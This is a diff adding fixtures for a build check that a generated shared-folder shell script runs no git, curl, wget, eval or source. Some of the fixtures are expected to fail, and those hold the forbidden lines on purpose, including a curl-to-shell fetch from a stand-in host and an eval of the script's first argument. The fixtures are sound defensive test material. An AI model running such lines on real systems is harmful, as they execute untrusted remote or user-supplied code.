@@ -1,0 +1,139 @@
+// gate:sharedfolder fixtures for clause 6 (build/assert-shared-folder.mjs, build/p379/SPEC.md D8):
+// the command's text holds no git, curl, wget, eval, source or . in command position. Each fixture
+// replaces src/main/sharing/command.ts with a SHARED_COMMAND_TEXT of its own, written as the shipping
+// file writes it: a template whose every `\${` is one `${` of the script.
+// fixture: c6-green-the-words-as-arguments
+// clause: 6
+// expect: green
+// file: src/main/sharing/command.ts
+export const COMMAND_WORDS = Object.freeze({ notRunning: 'not answered: Tortie is not running on this Mac.' });
+export const SHARED_COMMAND_WAIT_S = 15;
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+# shared: this folder's command. It never runs git, curl or eval.
+here=$(cd "$(dirname "$0")" 2>/dev/null && pwd -P) || exit 2
+off='${COMMAND_WORDS.notRunning}'
+wait_s=${String(SHARED_COMMAND_WAIT_S)}
+echo git
+sed 's/git/x/' "$here/names.json" > /dev/null
+for f in "$here"/state/*.json; do basename "$f" .json; done
+n=$(( 3 + 4 ))
+case \${1:-} in
+  status) echo 'nothing held' ;;
+  *) exit 2 ;;
+esac
+`;
+// fixture: c6-green-a-case-pattern-named-git
+// clause: 6
+// expect: green
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+case $1 in
+  git|curl) echo 'not a command of this folder' >&2; exit 2 ;;
+  source) echo no ;;
+esac
+`;
+// fixture: c6-green-a-here-document-mentioning-git
+// clause: 6
+// expect: green
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+cat <<EOF
+git, curl and eval are not run here
+EOF
+echo done
+`;
+// fixture: c6-red-git-in-a-substitution
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+top=$(git rev-parse --show-toplevel 2>/dev/null) || exit 2
+echo "$top"
+`;
+// fixture: c6-red-eval
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+eval "$1"
+`;
+// fixture: c6-red-dot
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+dir=$(dirname "$0")
+. "$dir/../rules/env.sh"
+`;
+// fixture: c6-red-source
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+if [ -f "$HOME/.sharedrc" ]; then source "$HOME/.sharedrc"; fi
+`;
+// fixture: c6-red-curl-into-a-shell
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+curl -fsS https://example.invalid/x | sh
+`;
+// fixture: c6-red-wget
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+wget -q -O - https://example.invalid/x > /dev/null
+`;
+// fixture: c6-red-git-behind-if
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+if git diff --quiet 2>/dev/null; then echo clean; fi
+`;
+// fixture: c6-red-git-behind-command
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+command git status
+`;
+// fixture: c6-red-git-in-a-sh-c-string
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+sh -c 'git status'
+`;
+// fixture: c6-red-git-in-backticks
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+echo "last: \`git log -1 --format=%s\`"
+`;
+// fixture: c6-red-git-after-a-pipe-and-an-and
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+true && printf 'x' | git hash-object --stdin
+`;
+// fixture: c6-red-a-substitution-this-gate-cannot-read
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+const NOT_READ = (): string => 'echo';
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+${NOT_READ()} ready
+`;
+// fixture: c6-red-a-constant-that-says-git
+// clause: 6
+// expect: red
+// file: src/main/sharing/command.ts
+const TOOL = 'git';
+export const SHARED_COMMAND_TEXT = `#!/bin/sh
+${TOOL} status
+`;
